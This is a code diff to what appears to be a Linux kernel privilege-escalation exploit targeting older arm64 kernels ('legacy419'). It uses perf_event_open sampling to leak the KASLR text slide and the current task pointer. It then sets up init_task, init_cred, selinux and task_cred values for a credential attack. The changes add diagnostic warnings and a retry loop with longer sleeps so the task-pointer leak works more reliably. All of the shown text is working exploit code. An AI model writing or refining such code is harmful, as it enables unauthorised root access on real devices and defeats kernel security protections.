@@ -135,18 +135,25 @@ namespace lsprivilege::session::backend {
             return static_cast<int>(syscall(__NR_perf_event_open, &pe, 0, -1, -1, 0));
         }
 
-        int collect(Prec *out, int max, int period, int mode, long it) {
+        int collect(Prec *out, int max, int period, int mode, long it, long sleep_ns = 1000L) {
             int fd = perf_open(period);
             const size_t data_sz = 4 * 1024 * 1024;
-            if (fd < 0) return 0;
+            if (fd < 0) {
+                pr_warning("legacy419: perf_event_open failed errno=%d\n", errno);
+                return 0;
+            }
             void *base = mmap(nullptr, data_sz + 4096, PROT_READ | PROT_WRITE, MAP_SHARED, fd, 0);
-            if (base == MAP_FAILED) { close(fd); return 0; }
+            if (base == MAP_FAILED) {
+                pr_warning("legacy419: perf mmap failed errno=%d\n", errno);
+                close(fd);
+                return 0;
+            }
             ioctl(fd, PERF_EVENT_IOC_RESET, 0);
             ioctl(fd, PERF_EVENT_IOC_ENABLE, 0);
             if (mode == 0) {
                 for (long i = 0; i < it; i++) syscall(SYS_getppid);
             } else if (mode == 2) {
-                struct timespec ts = {.tv_sec = 0, .tv_nsec = 1000};
+                struct timespec ts = {.tv_sec = 0, .tv_nsec = sleep_ns};
                 for (long i = 0; i < it; i++) syscall(SYS_nanosleep, &ts, nullptr);
             }
             ioctl(fd, PERF_EVENT_IOC_DISABLE, 0);
@@ -192,7 +199,10 @@ namespace lsprivilege::session::backend {
             int nc = 0, best = 0;
             uint64_t bs = 0;
             const int n = collect(rs.data(), static_cast<int>(N), 60, 0, 400000L);
-            if (n < 50) return false;
+            if (n < 50) {
+                pr_warning("legacy419: kaslr leak failed n=%d\n", n);
+                return false;
+            }
             for (size_t i = 0; i < static_cast<size_t>(n); i++) {
                 for (uint64_t h : kHot) {
                     uint64_t c = (rs[i].ip - 0xffffff8008080000ULL - h) & ~0x1fffffULL;
@@ -203,7 +213,10 @@ namespace lsprivilege::session::backend {
                     if (cnt[k] > best) { best = cnt[k]; bs = c; }
                 }
             }
-            if (best < 8) return false;
+            if (best < 8) {
+                pr_warning("legacy419: kaslr slide undetermined best=%d n=%d\n", best, n);
+                return false;
+            }
             s.text = 0xffffff8008080000ULL + bs;
             pr_success("legacy419: kaslr text=%016llx votes=%d\n",
                        (unsigned long long) s.text, best);
@@ -213,26 +226,42 @@ namespace lsprivilege::session::backend {
         bool leak_current(Legacy419 &s) {
             constexpr size_t N = 150000;
             std::vector<Prec> rs(N);
-            uint64_t vals[64]{};
-            int cnt[64]{};
-            int nv = 0, best = 0;
-            uint64_t bv = 0;
-            uint64_t lo = s.text + kScheduleOff, hi = lo + kScheduleLen;
-            const int n = collect(rs.data(), static_cast<int>(N), 60, 2, 30000L);
-            for (size_t i = 0; i < static_cast<size_t>(n); i++) {
-                if (rs[i].ip < lo || rs[i].ip >= hi) continue;
-                uint64_t v = rs[i].x25;
-                if (!is_task_ptr(v)) continue;
-                int k;
-                for (k = 0; k < nv; k++) if (vals[k] == v) break;
-                if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
-                cnt[k]++;
-                if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+            const uint64_t lo = s.text + kScheduleOff, hi = lo + kScheduleLen;
+            /* 1 us nanosleeps can expire before schedule_hrtimeout_range_clock
+             * reaches schedule() (t.task becomes NULL), leaving no samples in
+             * __schedule under load. Retry with a longer sleep that is
+             * guaranteed to block in __schedule. */
+            static const long kSleepNs[] = {1000L, 50000L, 50000L};
+            for (int attempt = 0; attempt < 3; attempt++) {
+                const long sleep_ns = kSleepNs[attempt];
+                const long it = sleep_ns >= 50000L ? 10000L : 30000L;
+                uint64_t vals[64]{};
+                int cnt[64]{};
+                int nv = 0, best = 0, in_func = 0;
+                uint64_t bv = 0;
+                const int n = collect(rs.data(), static_cast<int>(N), 60, 2, it, sleep_ns);
+                for (size_t i = 0; i < static_cast<size_t>(n); i++) {
+                    if (rs[i].ip < lo || rs[i].ip >= hi) continue;
+                    in_func++;
+                    uint64_t v = rs[i].x25;
+                    if (!is_task_ptr(v)) continue;
+                    int k;
+                    for (k = 0; k < nv; k++) if (vals[k] == v) break;
+                    if (k == nv) { if (nv >= 64) continue; vals[nv] = v; cnt[nv] = 0; nv++; }
+                    cnt[k]++;
+                    if (cnt[k] > best) { best = cnt[k]; bv = vals[k]; }
+                }
+                if (bv && best >= 3) {
+                    s.cur = bv;
+                    pr_success("legacy419: current=%016llx hits=%d/%d attempt=%d\n",
+                               (unsigned long long) bv, best, in_func, attempt + 1);
+                    return true;
+                }
+                pr_warning("legacy419: current leak attempt=%d failed n=%d in_func=%d best=%d\n",
+                           attempt + 1, n, in_func, best);
+                ms(100);
             }
-            if (!bv || best < 3) return false;
-            s.cur = bv;
-            pr_success("legacy419: current=%016llx hits=%d\n", (unsigned long long) bv, best);
-            return true;
+            return false;
         }
 
         void leak_own_stack(Legacy419 &s) {
@@ -518,7 +547,8 @@ namespace lsprivilege::session::backend {
         s.task_cred = decoded.task.cred;
         s.sock = static_cast<int>(socket(AF_INET, SOCK_DGRAM | SOCK_CLOEXEC, 0));
         if (s.sock < 0) return StageResult::Failed;
-        if (!leak_slide(s) || !leak_current(s)) { close(s.sock); return StageResult::Failed; }
+        if (!leak_slide(s)) { close(s.sock); return StageResult::Failed; }
+        if (!leak_current(s)) { close(s.sock); return StageResult::Failed; }
         s.task = s.text + s.init_task;
         pr_info("legacy419: cpus W=%d H_B=%d\n", s.cpu_w, s.cpu_h);
         pr_info("legacy419: text=%016llx current=%016llx init_task=%llx init_cred=%llx selinux=%llx task_cred=%x\n",
